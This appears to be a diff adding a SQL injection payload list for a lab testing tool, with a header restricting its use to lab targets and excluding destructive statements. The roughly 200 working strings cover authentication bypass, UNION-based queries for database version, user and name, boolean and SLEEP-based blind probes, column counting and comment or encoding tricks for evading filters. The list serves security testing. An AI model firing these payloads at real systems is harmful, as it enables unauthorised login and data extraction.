@@ -1,0 +1,215 @@
+# SQLi payloads -- LAB ONLY, harmless test strings
+# Used by lab-sqli-tester in MAX mode (default).
+# Every payload only reads lab data or tests a boolean / timing condition.
+# NO destructive statements here: no DROP, DELETE, UPDATE, INSERT, TRUNCATE.
+# Time-based payloads use SLEEP(1) only -- never a long sleep.
+# Never use on a real site. Lab targets only (localhost / 172.20.0.0/16).
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' /*
+" OR "1"="1
+' OR 1=1 --
+' OR 1=1#
+' OR 1=1/*
+admin' --
+admin'#
+admin'/*
+' OR 'x'='x
+' OR 'a'='a
+' OR ''='
+" OR ""="
+') OR ('1'='1
+') OR '1'='1' --
+' OR 1=1 LIMIT 1 --
+1 OR 1=1
+1' OR '1'='1
+1 OR 1=1 --
+1' OR 1=1 --
+1 UNION SELECT 1
+1 UNION SELECT 1,2
+1 UNION SELECT 1,2,3
+1 UNION SELECT 1,2,3,4
+1' UNION SELECT 1,2,3 --
+' UNION SELECT NULL,NULL --
+' UNION SELECT NULL,NULL,NULL --
+' UNION SELECT 'LAB','LAB' --
+' UNION SELECT 'LAB','LAB','LAB' --
+' UNION ALL SELECT NULL,NULL,NULL --
+1 UNION ALL SELECT 1,2,3 --
+' AND 1=1 --
+' AND 1=2 --
+" AND 1=1 --
+" AND 1=2 --
+' AND '1'='1
+' AND '1'='2
+1 AND 1=1
+1 AND 1=2
+1' AND '1'='1
+1' AND '1'='2
+' AND 1=1#
+' AND 1=2#
+' OR 1=1 AND '1'='1
+' OR 1=2 AND '1'='1
+' AND SLEEP(1) --
+' AND SLEEP(1)#
+' OR SLEEP(1) --
+1 AND SLEEP(1)
+1' AND SLEEP(1) --
+' AND (SELECT SLEEP(1)) --
+' AND (SELECT 1 FROM (SELECT SLEEP(1))x) --
+" AND SLEEP(1) --
+' UNION SELECT SLEEP(1) --
+' OR (SELECT SLEEP(1)) --
+' AND 1=(SELECT 1) --
+' AND 1=(SELECT 2) --
+' OR (SELECT 1)=1 --
+' OR (SELECT 2)=1 --
+' AND (SELECT COUNT(*) FROM users)>0 --
+' AND (SELECT COUNT(*) FROM users)=0 --
+' AND (SELECT SUBSTRING('LAB',1,1))='L' --
+' AND (SELECT ASCII(SUBSTRING('LAB',1,1)))=76 --
+' ORDER BY 1 --
+' ORDER BY 2 --
+' ORDER BY 3 --
+' ORDER BY 10 --
+1 ORDER BY 1
+1 ORDER BY 5
+' GROUP BY 1 --
+' GROUP BY 2 --
+' HAVING 1=1 --
+' AND 1=1 ORDER BY 1 --
+' AND 1=1 UNION SELECT 1 --
+' AND 1=1 UNION SELECT 1,2 --
+' AND 1=1 UNION SELECT 1,2,3 --
+' AND 1=2 UNION SELECT 1,2,3 --
+' UNION SELECT @@version --
+' UNION SELECT version() --
+' UNION SELECT user() --
+' UNION SELECT database() --
+' UNION SELECT schema() --
+' AND (SELECT 1)=1 --
+' AND (SELECT 2)=2 --
+' OR 'LAB'='LAB
+' OR 'LAB'='LAX
+" OR "LAB"="LAB
+' OR 1=1; --
+' OR 1=1 -- -
+' OR 1=1 --+
+' OR 1=1%23
+' OR 1=1/*comment*/
+' OR/**/1=1
+' OR/**/1=1--
+'/**/OR/**/1=1--
+' OR 1=1 --%0a
+' OR 1=1%09
+' OR 1=1%0a
+' OR 1=1%0d
+' OR 1=1%0b
+' OR 1=1%0c
+' OR 1=1%a0
+' OR 1=1%00
+' OR '1'='1' -- 
+' OR '1'='1' #
+' OR '1'='1'/*
+" OR "1"="1" --
+" OR "1"="1"#
+' OR "1"="1
+" OR '1'='1
+' OR 1=1 LIMIT 0,1 --
+' OR 1=1 LIMIT 1,1 --
+' AND 1=1 LIMIT 1 --
+1' OR 1=1 LIMIT 1 --
+1' OR '1'='1' --
+1' AND '1'='1' --
+1' AND '1'='2' --
+1' OR 1=1#
+1' OR 1=1/*
+1 AND SLEEP(1) --
+1' AND SLEEP(1)#
+1 OR SLEEP(1) --
+1' OR SLEEP(1) --
+1 UNION SELECT SLEEP(1)
+' AND (SELECT SLEEP(1) FROM users) --
+' AND IF(1=1,SLEEP(1),0) --
+' AND IF(1=2,SLEEP(1),0) --
+' OR IF(1=1,SLEEP(1),0) --
+" AND IF(1=1,SLEEP(1),0) --
+' AND (CASE WHEN 1=1 THEN SLEEP(1) END) --
+' AND (CASE WHEN 1=2 THEN SLEEP(1) END) --
+' AND 1=1 AND SLEEP(1) --
+' AND 1=2 AND SLEEP(1) --
+' UNION SELECT 1,@@version --
+' UNION SELECT 1,2,@@version --
+' UNION SELECT 1,2,3,@@version --
+' UNION SELECT NULL,@@version,NULL --
+' UNION SELECT NULL,version(),NULL --
+' UNION SELECT NULL,user(),NULL --
+' UNION SELECT NULL,database(),NULL --
+' AND (SELECT LENGTH('LAB'))=3 --
+' AND (SELECT LENGTH('LAB'))=4 --
+' AND (SELECT LENGTH(database()))>0 --
+' AND (SELECT LENGTH(database()))>100 --
+' OR (SELECT LENGTH(database()))>0 --
+' AND MID('LAB',1,1)='L' --
+' AND MID('LAB',1,1)='X' --
+' AND SUBSTR('LAB',1,1)='L' --
+' AND SUBSTR('LAB',1,1)='X' --
+' AND LEFT('LAB',1)='L' --
+' AND LEFT('LAB',1)='X' --
+' AND 'LAB' LIKE 'L%' --
+' AND 'LAB' LIKE 'X%' --
+' AND 'LAB' REGEXP '^L' --
+' AND 'LAB' RLIKE '^L' --
+' OR 'LAB' LIKE 'L%' --
+' OR 'LAB' LIKE 'X%' --
+1' ORDER BY 1 --
+1' ORDER BY 2 --
+1' ORDER BY 3 --
+1' ORDER BY 100 --
+1' GROUP BY 1 --
+1' HAVING 1=1 --
+' AND 1=1 -- -
+' AND 1=1 --+
+' AND 1=1%23
+" AND 1=1 --
+" AND 1=2 --
+" OR 1=1 --
+" OR 1=2 --
+" AND SLEEP(1) --
+" OR SLEEP(1) --
+" UNION SELECT 1,2,3 --
+" UNION SELECT NULL,NULL,NULL --
+') OR ('1'='1' --
+(') OR ('1'='1
+')) OR (('1'='1
+' OR 1=1 AND 'a'='a
+' OR 1=2 AND 'a'='a
+1 OR 1=1 AND 1=1
+1 OR 1=2 AND 1=1
+' AND 1=1 AND 1=1 --
+' AND 1=1 AND 1=2 --
+' OR '1'='1' OR '1'='1
+' AND '1'='1' AND '1'='1
+' AND '1'='1' AND '1'='2
+' OR 1=1 OR 1=1
+' OR 1=1 OR 1=2
+' AND 1=1 OR 1=1 --
+0 OR 1=1
+0' OR '1'='1
+-1 OR 1=1
+-1' OR '1'='1
+999 OR 1=1
+999' OR 1=1 --
+' OR 9=9 --
+' OR 9=8 --
+' AND 9=9 --
+' AND 9=8 --
+' OR true --
+' OR false --
+' OR TRUE --
+' OR 1 --
+' OR 0 --
+1 OR TRUE
+1 OR FALSE
+' AND TRUE --
+' AND FALSE --
